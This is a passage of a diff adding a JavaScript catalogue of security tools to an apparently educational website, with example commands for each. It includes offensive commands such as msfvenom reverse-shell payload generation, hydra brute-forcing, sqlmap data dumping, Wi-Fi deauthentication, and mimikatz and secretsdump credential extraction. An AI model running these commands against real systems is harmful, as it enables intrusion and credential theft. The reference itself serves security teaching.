+    cmds:[{ cmd:'dmitry -wines -o dmitry_results.txt target.com', note:'Run whois, IP, nameserver, email, and subdomain searches.' }] },
+  { name:'fierce', cat:'recon', label:'Recon',
+    desc:'A DNS reconnaissance tool. Helps locate non-contiguous IP space and hostnames using DNS.',
+    cmds:[{ cmd:'fierce --domain target.com', note:'Perform DNS enumeration against a target domain.' }] },
+  { name:'dnsrecon', cat:'recon', label:'Recon',
+    desc:'A DNS enumeration script. Supports zone transfers, brute-forcing, and standard record enumeration.',
+    cmds:[{ cmd:'dnsrecon -d target.com -t std', note:'Perform standard DNS record enumeration.' }] },
+  { name:'httpx', cat:'recon', label:'Recon',
+    desc:'A fast and multi-purpose HTTP toolkit. Probes hosts for live web services and gathers metadata like status codes and titles.',
+    cmds:[{ cmd:'httpx -l subdomains.txt -status-code -title', note:'Probe a list of subdomains and display status codes and page titles.' }] },
+  { name:'gau (GetAllUrls)', cat:'recon', label:'Recon',
+    desc:'Fetches known URLs from AlienVault OTX, the Wayback Machine, and Common Crawl for a given domain.',
+    cmds:[{ cmd:'gau target.com | tee urls.txt', note:'Fetch all known URLs for a domain and save them to a file.' }] },
+  { name:'trufflehog', cat:'recon', label:'Recon',
+    desc:'Searches for secrets (API keys, passwords, tokens) in git repositories, filesystems, and other sources.',
+    cmds:[{ cmd:'trufflehog git https://github.com/user/repo', note:'Scan a git repository for leaked secrets.' }] },
+
+  // SCANNING
+  { name:'nmap', cat:'scan', label:'Scanning',
+    desc:'The industry-standard network scanner. Host discovery, port scanning, service and OS detection, and NSE scripting.',
+    cmds:[
+      { cmd:'nmap -sn 192.168.1.0/24', note:'Ping sweep — discover live hosts without scanning ports.' },
+      { cmd:'nmap -sS 192.168.1.100', note:'TCP SYN scan (stealth) — fast and relatively quiet.' },
+      { cmd:'nmap -sV -O -p- 192.168.1.100', note:'Scan all ports, detect service versions and operating system.' },
+      { cmd:'nmap --script vuln 192.168.1.100', note:'Run NSE vulnerability scripts against the target.' },
+      { cmd:'nmap -A 192.168.1.100', note:'Aggressive scan: OS, version, scripts, and traceroute.' }
+    ] },
+  { name:'masscan', cat:'scan', label:'Scanning',
+    desc:'The fastest port scanner available. Can scan the entire IPv4 internet in under 6 minutes at high rates.',
+    cmds:[{ cmd:'masscan -p1-65535 192.168.1.100 --rate=1000', note:'Scan all TCP ports with a 1000 packets-per-second rate.' }] },
+  { name:'nikto', cat:'scan', label:'Scanning',
+    desc:'Web server vulnerability scanner. Checks for dangerous files, outdated software, and misconfigurations.',
+    cmds:[{ cmd:'nikto -h http://target.com -output report.html', note:'Scan a web server and save the results as an HTML report.' }] },
+
+  // EXPLOITATION
+  { name:'msfconsole', cat:'exploit', label:'Exploitation',
+    desc:'The Metasploit Framework console. Search, configure, and launch exploits against a target.',
+    cmds:[
+      { cmd:'search type:exploit platform:windows cve:2021', note:'Search for exploits matching specific criteria.' },
+      { cmd:'use exploit/multi/handler', note:'Select the multi/handler module for a reverse shell listener.' },
+      { cmd:'set PAYLOAD windows/x64/meterpreter/reverse_tcp', note:'Set the payload for the handler.' },
+      { cmd:'set LHOST 192.168.1.100', note:'Set the listening host (your IP).' },
+      { cmd:'exploit', note:'Launch the module.' }
+    ] },
+  { name:'msfvenom', cat:'exploit', label:'Exploitation',
+    desc:'Payload generator. Creates standalone executables, scripts, and encoders for Metasploit.',
+    cmds:[
+      { cmd:'msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.1.100 LPORT=4444 -f exe -o shell.exe', note:'Generate a Windows reverse shell executable.' },
+      { cmd:'msfvenom -p cmd/unix/reverse_python LHOST=192.168.1.100 LPORT=4444 -f raw > shell.py', note:'Generate a Python reverse shell script.' }
+    ] },
+  { name:'searchsploit', cat:'exploit', label:'Exploitation',
+    desc:'Command-line search for the Exploit-DB database. Find public exploits for specific software and versions.',
+    cmds:[{ cmd:'searchsploit apache 2.4.49', note:'Search for Apache 2.4.49 exploits.' }] },
+
+  // PASSWORD
+  { name:'hydra', cat:'password', label:'Password',
+    desc:'Fast network login cracker. Supports SSH, FTP, HTTP, MySQL, and dozens of other protocols.',
+    cmds:[
+      { cmd:'hydra -l admin -P passwords.txt ftp://192.168.1.1', note:'Brute-force FTP login with a known username and a password list.' },
+      { cmd:'hydra -L users.txt -P passwords.txt ssh://192.168.1.1', note:'Brute-force SSH with both username and password lists.' },
+      { cmd:'hydra -l admin -P passwords.txt 192.168.1.1 http-post-form "/login:user=^USER^&pass=^PASS^:Invalid"', note:'Brute-force an HTTP POST login form.' }
+    ] },
+  { name:'john (John the Ripper)', cat:'password', label:'Password',
+    desc:'Fast offline password cracker. Supports hundreds of hash types, wordlists, and rule-based attacks.',
+    cmds:[
+      { cmd:'john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt', note:'Crack hashes using the rockyou wordlist.' },
+      { cmd:'john --format=raw-md5 hash.txt', note:'Crack raw MD5 hashes with an explicit format.' },
+      { cmd:'john --show hash.txt', note:'Display cracked passwords from the pot file.' }
+    ] },
+  { name:'hashcat', cat:'password', label:'Password',
+    desc:'GPU-accelerated password recovery. Extremely fast for large hash sets, with dictionary, mask, and hybrid attack modes.',
+    cmds:[
+      { cmd:'hashcat -m 0 -a 0 hash.txt wordlist.txt', note:'Crack MD5 hashes with a straight dictionary attack (mode 0 = MD5, attack 0 = straight).' },
+      { cmd:'hashcat -m 1000 -a 0 hashes.txt rockyou.txt -r best64.rule', note:'Crack NTLM hashes with a rule-based attack.' }
+    ] },
+  { name:'crunch', cat:'password', label:'Password',
+    desc:'A wordlist generator. Creates custom wordlists based on specified character sets and length ranges.',
+    cmds:[{ cmd:'crunch 8 12 abcdef123456 -o wordlist.txt', note:'Generate a wordlist with lengths 8 to 12 using only the specified characters.' }] },
+  { name:'hash-identifier', cat:'password', label:'Password',
+    desc:'A simple tool that identifies the type of a given hash (MD5, SHA1, bcrypt, etc.).',
+    cmds:[{ cmd:'hash-identifier', note:'Interactive prompt — paste a hash to identify its type.' }] },
+
+  // WEB
+  { name:'sqlmap', cat:'web', label:'Web App',
+    desc:'Automates detection and exploitation of SQL injection flaws. Can enumerate databases, tables, and dump data.',
+    cmds:[
+      { cmd:'sqlmap -u "http://target.com/page?id=1" --dbs', note:'Enumerate databases on a potentially vulnerable page.' },
+      { cmd:'sqlmap -u "http://target.com/page?id=1" -D database --tables', note:'List tables within a specific database.' },
+      { cmd:'sqlmap -u "http://target.com/page?id=1" -D database -T users --dump', note:'Dump the contents of a specific table.' }
+    ] },
+  { name:'gobuster', cat:'web', label:'Web App',
+    desc:'Brute-force tool for directories, files, DNS subdomains, and virtual hosts on web servers.',
+    cmds:[
+      { cmd:'gobuster dir -u https://target.com -w wordlist.txt -x php,html,js', note:'Enumerate directories and files with common extensions.' },
+      { cmd:'gobuster dns -d target.com -w subdomains.txt', note:'Discover DNS subdomains.' },
+      { cmd:'gobuster vhost -u https://target.com --append-domain -w wordlist.txt', note:'Brute-force virtual hosts.' }
+    ] },
+  { name:'ffuf', cat:'web', label:'Web App',
+    desc:'A fast web fuzzer. The FUZZ keyword can be placed anywhere in a request — path, parameter, header, or Host.',
+    cmds:[
+      { cmd:'ffuf -u https://target.com/FUZZ -w wordlist.txt', note:'Basic directory and file discovery.' },
+      { cmd:'ffuf -w paramnames.txt -u https://target.com/script.php?FUZZ=test', note:'Fuzz URL parameters to discover hidden inputs.' },
+      { cmd:'ffuf -w vhosts.txt -u https://target.com -H "Host: FUZZ"', note:'Fuzz the Host header to discover virtual hosts.' }
+    ] },
+  { name:'burpsuite', cat:'web', label:'Web App',
+    desc:'The leading web application security testing platform. Intercept, modify, replay, and fuzz HTTP traffic.',
+    cmds:[
+      { cmd:'burpsuite', note:'Launch the Burp Suite GUI and configure your browser to proxy through it.' },
+      { cmd:'burpsuite --use-defaults', note:'Start Burp with default settings (overwrites saved settings).' }
+    ] },
+  { name:'wpscan', cat:'web', label:'Web App',
+    desc:'WordPress vulnerability scanner. Enumerates plugins, themes, users, and known vulnerabilities.',
+    cmds:[{ cmd:'wpscan --url https://target.com --enumerate u', note:'Enumerate WordPress users.' }] },
+  { name:'feroxbuster', cat:'web', label:'Web App',
+    desc:'A fast, recursive content discovery tool written in Rust. Designed to brute-force directories and files.',
+    cmds:[{ cmd:'feroxbuster -u https://target.com -w wordlist.txt', note:'Recursively discover content on a web server.' }] },
+  { name:'nuclei', cat:'web', label:'Web App',
+    desc:'A fast, template-based vulnerability scanner. Uses a vast community library of templates to detect known flaws.',
+    cmds:[{ cmd:'nuclei -u https://target.com -t cves/', note:'Scan a target using CVE templates.' }] },
+  { name:'arjun', cat:'web', label:'Web App',
+    desc:'An HTTP parameter discovery suite. Finds hidden GET and POST parameters in web applications.',
+    cmds:[{ cmd:'arjun -u https://target.com/endpoint', note:'Discover hidden parameters on a specific URL.' }] },
+  { name:'wfuzz', cat:'web', label:'Web App',
+    desc:'A flexible web application fuzzer. Replaces the FUZZ keyword in requests with payloads from a wordlist.',
+    cmds:[{ cmd:'wfuzz -c -z file,wordlist.txt --hc 404 https://target.com/FUZZ', note:'Fuzz directories, hiding 404 responses.' }] },
+  { name:'subjack', cat:'web', label:'Web App',
+    desc:'A subdomain takeover detection tool. Checks for dangling CNAME records that can be claimed.',
+    cmds:[{ cmd:'subjack -w subdomains.txt -t 100 -timeout 30 -ssl', note:'Check a list of subdomains for takeover vulnerabilities.' }] },
+
+  // WIRELESS
+  { name:'aircrack-ng', cat:'wireless', label:'Wireless',
+    desc:'A complete suite for Wi-Fi security assessment — capture packets, crack WEP/WPA keys, and audit wireless networks.',
+    cmds:[
+      { cmd:'sudo airmon-ng start wlan0', note:'Put the wireless interface into monitor mode.' },
+      { cmd:'sudo airodump-ng wlan0mon', note:'Scan for nearby wireless networks and capture packets.' },
+      { cmd:'aircrack-ng -w password.lst -b 00:14:6C:7E:40:80 capture.cap', note:'Crack a WPA/WPA2 key from a captured handshake.' }
+    ] },
+  { name:'aireplay-ng', cat:'wireless', label:'Wireless',
+    desc:'Packet injection tool for wireless networks. Used for deauthentication attacks to capture handshakes.',
+    cmds:[{ cmd:'sudo aireplay-ng -0 5 -a AA:BB:CC:DD:EE:FF -c 11:22:33:44:55:66 wlan0mon', note:'Send deauthentication packets to force a client to reconnect, capturing the handshake.' }] },
+
+  // SNIFFING
+  { name:'wireshark', cat:'sniff', label:'Sniffing',
+    desc:'The world\'s foremost network protocol analyzer. Capture and inspect traffic in real time or from a file.',
+    cmds:[
+      { cmd:"wireshark -i eth0 -f 'tcp port 80'", note:'Capture HTTP traffic on eth0.' },
+      { cmd:'ip.addr == 192.168.1.100', note:'Display filter — show only traffic to or from one host.' },
+      { cmd:'http.response.code >= 400', note:'Display filter — show HTTP error responses.' }
+    ] },
+  { name:'tcpdump', cat:'sniff', label:'Sniffing',
+    desc:'A powerful command-line packet analyzer. Lightweight and available on almost every Linux system.',
+    cmds:[
+      { cmd:'tcpdump -i eth0 -nn port 80', note:'Capture HTTP traffic on eth0 with numeric output.' },
+      { cmd:'tcpdump -i eth0 -w capture.pcap', note:'Capture packets to a file for later analysis.' }
+    ] },
+  { name:'ettercap', cat:'sniff', label:'Sniffing',
+    desc:'A comprehensive suite for man-in-the-middle attacks. Sniff, intercept, and log network traffic.',
+    cmds:[{ cmd:'ettercap -T -q -i eth0', note:'Run Ettercap in text mode with a quiet interface.' }] },
+  { name:'netcat (nc)', cat:'sniff', label:'Sniffing',
+    desc:'The "Swiss army knife" of networking. Open TCP/UDP connections, listen on ports, transfer files, and create shells.',
+    cmds:[
+      { cmd:'nc -lvnp 4444', note:'Start a listener on port 4444 for an incoming connection.' },
+      { cmd:'nc 192.168.1.100 4444', note:'Connect to a remote host on port 4444.' },
+      { cmd:'nc -lvnp 4444 > received_file', note:'Receive a file over a listener.' }
+    ] },
+
+  // FORENSICS
+  { name:'volatility', cat:'forensics', label:'Forensics',
+    desc:'The go-to framework for memory forensics. Analyze RAM dumps to extract processes, network connections, and artefacts.',
+    cmds:[
+      { cmd:'volatility -f memory.dump imageinfo', note:'Identify the operating system profile of a memory dump.' },
+      { cmd:'volatility -f memory.dump --profile=Win7SP1x64 pslist', note:'List running processes from a Windows memory dump.' }
+    ] },
+  { name:'binwalk', cat:'forensics', label:'Forensics',
+    desc:'A firmware analysis tool. Scans binary files for embedded filesystems, compressed archives, and other signatures.',
+    cmds:[{ cmd:'binwalk firmware.bin', note:'Scan a firmware image for embedded content.' }] },
+
+  // SOCIAL ENGINEERING
+  { name:'social-engineer-toolkit (SET)', cat:'social', label:'Social Eng.',
+    desc:'A framework for social-engineering attacks: phishing, credential harvesting, and pretexting. Used in authorized red-team engagements.',
+    cmds:[{ cmd:'sudo setoolkit', note:'Launch the Social-Engineer Toolkit interactive menu.' }] },
+  { name:'gophish', cat:'social', label:'Social Eng.',
+    desc:'An open-source phishing framework for running simulated phishing campaigns and measuring employee awareness.',
+    cmds:[{ cmd:'./gophish', note:'Start the GoPhish server and access the web dashboard.' }] },
+
+  // ACTIVE DIRECTORY
+  { name:'impacket', cat:'ad', label:'Active Directory',
+    desc:'A collection of Python classes for working with network protocols. Includes tools for Kerberos, SMB, and credential dumping.',
+    cmds:[
+      { cmd:'impacket-secretsdump domain/user:password@target', note:'Dump SAM and LSA secrets from a Windows target.' },
+      { cmd:'impacket-psexec domain/user:password@target', note:'Execute commands remotely via SMB.' }
+    ] },
+  { name:'bloodhound', cat:'ad', label:'Active Directory',
+    desc:'A graph-based tool for visualizing and analyzing Active Directory trust relationships and attack paths.',
+    cmds:[{ cmd:'bloodhound-python -d domain.local -u user -p password -ns dc.domain.local -c All', note:'Collect all AD data for BloodHound analysis.' }] },
+  { name:'mimikatz', cat:'ad', label:'Active Directory',
+    desc:'A post-exploitation tool for extracting plaintext credentials, hashes, and Kerberos tickets from Windows memory.',
+    cmds:[{ cmd:'mimikatz # sekurlsa::logonpasswords', note:'Extract plaintext passwords and hashes from LSASS memory.' }] },
+  { name:'responder', cat:'ad', label:'Active Directory',
+    desc:'An LLMNR, NBT-NS, and mDNS poisoner. Captures NTLMv1/v2 hashes by responding to broadcast name resolution requests.',
+    cmds:[
+      { cmd:'sudo responder -I eth0 -wrf', note:'Full poisoning mode: WPAD, NBT-NS, and fingerprinting.' },
+      { cmd:'sudo responder -I eth0 -A', note:'Analyze mode — observe without poisoning.' }
+    ] },
+  { name:'netexec (nxc)', cat:'ad', label:'Active Directory',
+    desc:'The successor to CrackMapExec. A network execution tool for SMB, LDAP, MSSQL, WinRM, and more.',
+    cmds:[
+      { cmd:'nxc smb targets.txt -u user -p password --shares', note:'Enumerate SMB shares across a list of hosts.' },
+      { cmd:'nxc ldap dc.domain.local -u user -p password --users', note:'Enumerate domain users via LDAP.' }
+    ] },
+
+  // CLOUD
+  { name:'prowler', cat:'cloud', label:'Cloud Security',
+    desc:'An open-source security tool for AWS, Azure, and GCP. Runs hundreds of checks against CIS, NIST, and other benchmarks.',
+    cmds:[
+      { cmd:'prowler aws', note:'Run a full security audit against your AWS account using default credentials.' },
+      { cmd:'prowler aws -R arn:aws:iam::123456789012:role/audit-role', note:'Scan another account by assuming a role.' }
+    ] },
+  { name:'cloudfox', cat:'cloud', label:'Cloud Security',
+    desc:'Helps penetration testers gain situational awareness in unfamiliar cloud environments and find exploitable attack paths.',
+    cmds:[{ cmd:'cloudfox aws --profile myprofile all-checks', note:'Run all AWS enumeration checks with sane defaults.' }] },
+  { name:'scoutsuite', cat:'cloud', label:'Cloud Security',
+    desc:'A multi-cloud security auditing tool. Collects configuration data and highlights risky settings across AWS, Azure, and GCP.',
+    cmds:[{ cmd:'scout aws', note:'Run a security audit of your AWS environment using the default profile.' }] },
+
+  // REVERSE ENGINEERING
+  { name:'radare2 (r2)', cat:'re', label:'Reverse Eng.',
+    desc:'A complete, low-level reverse engineering framework. Disassemble, debug, patch, and analyze binaries from the command line.',
+    cmds:[
+      { cmd:'r2 -A ./binary', note:'Open a binary and run auto-analysis.' },
+      { cmd:'> afl', note:'List all identified functions after analysis.' },
+      { cmd:'> px 32', note:'Print a 32-byte hexdump of the current block.' }
+    ] },
+  { name:'ghidra-cli', cat:'re', label:'Reverse Eng.',
+    desc:'A command-line interface for Ghidra, enabling headless automation of disassembly, decompilation, and analysis tasks.',
+    cmds:[{ cmd:'ghidra analyze --project myproject --import ./binary', note:'Import and auto-analyze a binary headlessly.' }] },
+  { name:'ROPgadget', cat:'re', label:'Binary Exploitation',
+    desc:'Searches for ROP gadgets in binaries, essential for building return-oriented programming chains.',
+    cmds:[
+      { cmd:'ROPgadget --binary ./vulnerable_server --only "pop|ret"', note:'Find only pop/ret gadgets.' },
+      { cmd:'ROPgadget --binary ./vulnerable_server | grep "pop rdx"', note:'Search for a specific gadget.' }
+    ] },
+  { name:'pwntools', cat:'re', label:'Binary Exploitation',
+    desc:'A CTF framework and exploit development library for Python. Simplifies interaction with processes, sockets, and binary data.',
+    cmds:[{ cmd:'from pwn import *; p = process("./binary")', note:'Basic Python snippet to spawn and interact with a local binary.' }] },
+
+  // IDS / AUDITING
+  { name:'snort', cat:'ids', label:'IDS / IPS',
+    desc:'A classic open-source intrusion detection and prevention system. Uses rule-based analysis to detect malicious network traffic.',
+    cmds:[{ cmd:'snort -A console -q -c /etc/snort/snort.conf -i eth0', note:'Run Snort in console alert mode on interface eth0.' }] },
+  { name:'suricata', cat:'ids', label:'IDS / IPS',
+    desc:'A high-performance, open-source IDS/IPS and network security monitoring engine. Supports multi-threading and Lua scripting.',
+    cmds:[{ cmd:'suricata -c /etc/suricata/suricata.yaml -i eth0', note:'Run Suricata on interface eth0 using the default configuration.' }] },
+  { name:'zeek (Bro)', cat:'ids', label:'IDS / IPS',
+    desc:'A powerful network analysis framework that produces structured logs for extensive post-capture analysis.',
+    cmds:[{ cmd:'zeek -i eth0 local', note:'Analyze live traffic on eth0 using the "local" script.' }] },
+  { name:'lynis', cat:'ids', label:'System Auditing',
+    desc:'A security auditing tool for Linux and Unix systems. It performs hundreds of checks and provides a hardening index score.',
+    cmds:[{ cmd:'sudo lynis audit system', note:'Run a full system audit and view the hardening suggestions.' }] },
+  { name:'osquery', cat:'ids', label:'System Auditing',
+    desc:'An operating system instrumentation framework. Uses SQL-like queries to explore system state — processes, users, network connections, and more.',
+    cmds:[{ cmd:'osqueryi "SELECT * FROM processes;"', note:'Query running processes using an interactive SQL shell.' }] },
+  { name:'chkrootkit', cat:'ids', label:'System Auditing',
+    desc:'A lightweight tool that scans local systems for known rootkit signatures and signs of compromise.',
+    cmds:[{ cmd:'sudo chkrootkit -q', note:'Run a quiet scan, showing only potential infections.' }] }
+];
+const htGrid    = document.getElementById('htGrid');
+const htFilters = document.getElementById('htFilters');
+let htCategory  = 'all';
+function renderHT() {
+  const filtered = htCategory === 'all' ? HT_TOOLS : HT_TOOLS.filter(t => t.cat === htCategory);
+  htGrid.innerHTML = filtered.map(t => `
+    <div class="ht-card">
+      <div class="ht-card-head">
+        <span class="ht-name">${t.name}</span>
+        <span class="ht-cat-badge">${t.label}</span>
+      </div>
+      <p class="ht-desc">${t.desc}</p>
+      ${t.cmds.map(c => `
+        <div class="ht-cmd">
+          <code>${c.cmd}</code>
+          <span class="ht-note">${c.note}</span>
+        </div>
+      `).join('')}
+    </div>
+  `).join('');
+}
+htFilters.addEventListener('click', (e) => {
+  const btn = e.target.closest('.ht-filter');
+  if (!btn) return;
+  htFilters.querySelectorAll('.ht-filter').forEach(b => b.classList.remove('active'));
+  btn.classList.add('active');
+  htCategory = btn.dataset.cat;
+  renderHT();
+});
+renderHT();
+
+/* =========================================================
+   13. Reveal-on-scroll
+   ========================================================= */
+if ('IntersectionObserver' in window && !window.matchMedia('(prefers-reduced-motion: reduce)').matches) {
+  const observer = new IntersectionObserver((entries) => {
+    entries.forEach(entry => {
+      if (entry.isIntersecting) {
+        entry.target.style.opacity = '1';
+        entry.target.style.transform = 'translateY(0)';
+        observer.unobserve(entry.target);
+      }
+    });
+  }, { threshold: 0.08, rootMargin: '0px 0px -40px 0px' });
+  document.querySelectorAll('.card, .tool, .quiz-box, .crypto, .risk-tool, .cert, .actor, .career-card, .timeline-item, .hub-card, .kali-card, .ht-card').forEach(el => {
+    el.style.opacity = '0';
+    el.style.transform = 'translateY(14px)';
+    el.style.transition = 'opacity .5s ease, transform .5s ease';
+    observer.observe(el);
+  });
+}
+</script>
+</body>
+</html>
